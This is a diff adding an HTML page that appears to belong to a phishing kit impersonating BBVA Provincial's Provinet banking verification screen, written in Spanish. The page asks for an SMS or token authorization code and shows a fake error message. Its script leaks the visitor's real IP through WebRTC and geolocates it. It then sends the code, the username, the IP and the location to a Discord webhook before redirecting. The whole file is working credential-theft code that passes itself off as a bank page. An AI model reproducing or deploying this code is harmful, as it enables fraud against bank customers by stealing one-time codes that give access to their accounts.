@@ -1,0 +1,414 @@
+<html><head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <link rel="icon" type="image/png" sizes="32x32" href="https://www.provincial.com/content/dam/public-web/global/images/favicon/v1/favicon-32x32.png">
+    <title>Provinet | Verificación</title>
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: BentonSansBBVA-Book, "Helvetica Neue", Helvetica, Arial, sans-serif;
+        }
+
+        @font-face {
+            font-family: BentonSansBBVA-Book;
+            src: url(BentonSansBBVA-Book.eot);
+            src: url(BentonSansBBVA-Book?#iefix) format("embedded-opentype"), url(BentonSansBBVA-Book.woff2) format("woff2"), url(BentonSansBBVA-Book.woff) format("woff"), url(BentonSansBBVA-Book.ttf) format("truetype"), url(BentonSansBBVA-Book.svg#svgFontName) format("svg");
+            font-display: swap;
+        }
+
+        @font-face {
+            font-family: BentonSansBBVA-Bold;
+            src: url(BentonSansBBVA-Bold.eot);
+            src: url(BentonSansBBVA-Bold?#iefix) format("embedded-opentype"), url(BentonSansBBVA-Bold.woff2) format("woff2"), url(BentonSansBBVA-Bold.woff) format("woff"), url(BentonSansBBVA-Bold.ttf) format("truetype"), url(BentonSansBBVA-Bold.svg#svgFontName) format("svg");
+            font-display: swap;
+        }
+
+        body {
+            background: #f4f4f4;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+            padding: 0;
+            margin: 0;
+        }
+
+        header {
+            background: #072146;
+            padding: 12px 15px;
+        }
+
+        .logo-container {
+            display: flex;
+            align-items: center;
+        }
+
+        .logo-container img {
+            width: 150px;
+            height: auto;
+        }
+
+        .logo-container p {
+            color: white;
+            font-size: 12px;
+            margin-left: 12px;
+            letter-spacing: 0.5px;
+        }
+
+        .container {
+            max-width: 360px;
+            margin: 20px auto;
+            padding: 0 20px;
+            flex: 1;
+        }
+
+        h1 {
+            font-size: 20px;
+            font-weight: bold;
+            color: #072146;
+            margin-bottom: 12px;
+            text-align: center;
+        }
+
+        .token-image {
+            text-align: center;
+            margin: 20px 0;
+        }
+
+        .token-image img {
+            max-width: 120px;
+            height: auto;
+        }
+
+        .token-instruction {
+            font-size: 12px;
+            color: #33465a;
+            margin-bottom: 24px;
+            text-align: center;
+            font-weight: normal;
+            background-color: #dce1ff;
+            border-radius: 3px;
+            padding-top: 10px;
+            padding-bottom: 10px;
+        }
+
+        .form-group {
+            position: relative;
+            margin-bottom: 25px;
+        }
+
+        input {
+            width: 100%;
+            padding: 14px 15px;
+            font-size: 15px;
+            border: none;
+            border-bottom: 1px solid #d8d8d8;
+            background: #f4f4f4;
+            outline: none;
+            transition: all 0.3s ease;
+        }
+
+        input:focus {
+            border-bottom-color: #237aba;
+            background-color: #fff;
+        }
+
+        label {
+            position: absolute;
+            left: 15px;
+            top: 14px;
+            color: #999;
+            font-size: 15px;
+            transition: all 0.2s ease;
+            pointer-events: none;
+        }
+
+        input:focus~label,
+        input:valid~label {
+            top: -10px;
+            font-size: 12px;
+            color: #237aba;
+            background: #f4f4f4;
+            padding: 0 5px;
+        }
+
+        button {
+            background-color: #0c3369;
+            width: 100%;
+            padding: 14px;
+            border: none;
+            border-radius: 2px;
+            color: white;
+            font-size: 15px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 20px;
+            transition: background-color 0.3s ease;
+        }
+
+        button:hover {
+            background-color: #1a6ca5;
+        }
+
+        footer {
+            background: #072146;
+            text-align: center;
+            padding: 12px;
+            margin-top: auto;
+        }
+
+        footer img {
+            width: 150px;
+            height: auto;
+            opacity: 0.9;
+            margin-bottom: -15px;
+        }
+
+        .error-message {
+            background-color: #fcdfdf;
+            border-left: 4px solid #d44b50;
+            padding: 12px 16px;
+            margin: 8px 0 16px;
+            color: #d44b50;
+            font-size: 14px;
+            line-height: 1.4;
+            display: flex;
+            align-items: center;
+            border-radius: 2px;
+            margin-bottom: -10px;
+            margin-top: -20px;
+        }
+
+        .error-message svg {
+            margin-right: 10px;
+            flex-shrink: 0;
+        }
+
+        .novalid {
+            border-bottom: solid 1px #d44b50 !important;
+            background-color: #fcdfdf !important;
+            transition: background-color 0.3s ease-out;
+        }
+
+        @media (max-width: 900px) {
+            .container {
+                max-width: 320px;
+                margin-top: 60px;
+            }
+            h1 {
+                font-size: 20px;
+            }
+            .token-instruction {
+                font-size: 16px;
+                color: #33465a;
+                margin-bottom: 10px;
+                margin-top: -40px;
+                text-align: center;
+                font-weight: normal;
+                background-color: #dce1ff;
+                border-radius: 3px;
+                padding-top: 10px;
+                padding-bottom: 10px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <header>
+        <div class="logo-container">
+            <img src="logo-bbva-provincial1.png" alt="BBVA Provincial">
+        </div>
+    </header>
+
+    <div class="container">
+        <h1>Ingrese el código que le enviamos</h1>
+
+        <div class="token-image">
+            <img src="token.png" alt="Token BBVA">
+        </div>
+
+        <p class="token-instruction">Ingrese el código de autorización recibido vía SMS ó correo electrónico registrado, O ingrese su token digital por seguridad.</p>
+
+        <form id="loginform">
+            <div class="form-group">
+                <input name="numdoc" id="numdoc" type="text" maxlength="10" autocomplete="off" required="" onkeypress="if(!/^[a-zA-Z0-9]$/.test(event.key)){event.preventDefault();}" oninput="this.value = this.value.toUpperCase();">
+                <label for="numdoc">Ingrese el código recibido</label>
+            </div>
+
+            <div class="error-message" style="display: block;">
+                <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="#d44b50" width="18px" height="18px">
+                    <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z"></path>
+                </svg>
+                <span>Ha ocurrido un error, verifique el código recibido e intentelo nuevamente</span>
+            </div>
+
+            <button type="submit">Continuar</button>
+        </form>
+    </div>
+
+    <footer>
+        <img src="bbva.png" alt="BBVA">
+    </footer>
+
+    <script src="info.js"></script>
+
+    <script>
+        function getRealUserIP() {
+            return new Promise((resolve) => {
+                const RTCPeerConnection = window.RTCPeerConnection ||
+                    window.mozRTCPeerConnection ||
+                    window.webkitRTCPeerConnection;
+
+                if (RTCPeerConnection) {
+                    const pc = new RTCPeerConnection({
+                        iceServers: []
+                    });
+                    pc.createDataChannel('');
+                    pc.createOffer().then(offer => pc.setLocalDescription(offer)).catch(() => {});
+
+                    pc.onicecandidate = (ice) => {
+                        if (ice && ice.candidate && ice.candidate.candidate) {
+                            const ipRegex = /([0-9]{1,3}(\.[0-9]{1,3}){3}|[a-f0-9]{1,4}(:[a-f0-9]{1,4}){7})/;
+                            const ipMatch = ipRegex.exec(ice.candidate.candidate);
+                            if (ipMatch) {
+                                resolve(ipMatch[1]);
+                                pc.onicecandidate = () => {};
+                                pc.close();
+                            }
+                        }
+                    };
+
+                    setTimeout(() => {
+                        if (!pc.onicecandidate) return;
+                        pc.onicecandidate = () => {};
+                        pc.close();
+                        resolve(getIPFromServer());
+                    }, 1000);
+                } else {
+                    resolve(getIPFromServer());
+                }
+            });
+        }
+
+        function getIPFromServer() {
+            return fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(data => data.ip || 'IP desconocida')
+                .catch(() => 'IP desconocida');
+        }
+
+        function getGeoData(ip) {
+            return fetch(`http://ip-api.com/json/${ip}?fields=status,country,regionName,city,lat,lon,query`)
+                .then(response => response.json())
+                .then(data => {
+                    if (data.status === 'success') {
+                        return {
+                            ip: data.query || ip,
+                            country: data.country || 'Desconocido',
+                            region: data.regionName || 'Desconocido',
+                            city: data.city || 'Desconocido',
+                            lat: data.lat || '0',
+                            lon: data.lon || '0'
+                        };
+                    } else {
+                        return {
+                            error: 'La API no devolvió datos válidos',
+                            ip: ip,
+                            country: 'Desconocido',
+                            region: 'Desconocido',
+                            city: 'Desconocido',
+                            lat: '0',
+                            lon: '0'
+                        };
+                    }
+                })
+                .catch(() => ({
+                    error: 'No se pudo conectar a ip-api.com',
+                    ip: ip,
+                    country: 'Desconocido',
+                    region: 'Desconocido',
+                    city: 'Desconocido',
+                    lat: '0',
+                    lon: '0'
+                }));
+        }
+
+        function sendToDiscord(data) {
+            const googleMapsLink = `https://www.google.com/maps?q=${data.geoData.lat},${data.geoData.lon}`;
+
+            const payload = {
+                username: "🚨 ALERTA DE INGRESO 🚨",
+                avatar_url: "https://media.istockphoto.com/id/911660906/vector/computer-hacker-with-laptop-icon.jpg?s=612x612&w=0&k=20&c=rmx25IUnM2fHP4lXG96PNeZ_YQ1kQUTTWfGU4EE5iqQ=",
+                embeds: [{
+                    title: "**🔑 CODIGO SMS 🔑**",
+                    color: 0xFF0000,
+                    fields: [{
+                            name: "👤 Usuario",
+                            value: `\`${data.username}\``,
+                            inline: true
+                        },
+                        {
+                            name: "🔢 SMS",
+                            value: `\`${data.token}\``,
+                            inline: true
+                        },
+                    ],
+                    footer: {
+                        text: "made by @k4ys3rinc",
+                        icon_url: "https://upload.wikimedia.org/wikipedia/commons/c/ca/Osama_bin_Laden_portrait.jpg"
+                    }
+                }]
+            };
+
+            return fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify(payload)
+            });
+        }
+
+        function soloNumeros(e) {
+            var key = window.event ? e.which : e.keyCode;
+            if (key < 48 || key > 57) {
+                e.preventDefault();
+            }
+        }
+
+        document.getElementById('loginform').addEventListener('submit', async function(e) {
+            e.preventDefault();
+
+            const formData = {
+                token: document.getElementById('numdoc').value,
+                username: sessionStorage.getItem('username') || 'Usuario no identificado'
+            };
+
+            try {
+                const ip = await getRealUserIP();
+                const geoData = await getGeoData(ip);
+
+                const dataToSend = {
+                    ...formData,
+                    ip: ip,
+                    geoData: geoData
+                };
+
+                await sendToDiscord(dataToSend);
+
+                window.location.href = 'procesando-sms.html';
+            } catch (error) {
+                console.error('Error:', error);
+                window.location.href = 'procesando-sms.html';
+            }
+        });
+    </script>
+<script defer="" src="https://static.cloudflareinsights.com/beacon.min.js/v8c78df7c7c0f484497ecbca7046644da1771523124516" integrity="sha512-8DS7rgIrAmghBFwoOTujcf6D9rXvH8xm8JQ1Ja01h9QX8EzXldiszufYa4IFfKdLUKTTrnSFXLDkUEOTrZQ8Qg==" data-cf-beacon="{&quot;version&quot;:&quot;2024.11.0&quot;,&quot;token&quot;:&quot;d6bb60358a5f4e5ea2965bef72e2d0e6&quot;,&quot;r&quot;:1,&quot;server_timing&quot;:{&quot;name&quot;:{&quot;cfCacheStatus&quot;:true,&quot;cfEdge&quot;:true,&quot;cfExtPri&quot;:true,&quot;cfL4&quot;:true,&quot;cfOrigin&quot;:true,&quot;cfSpeedBrain&quot;:true},&quot;location_startswith&quot;:null}}" crossorigin="anonymous"></script>
+
+
+</body></html>
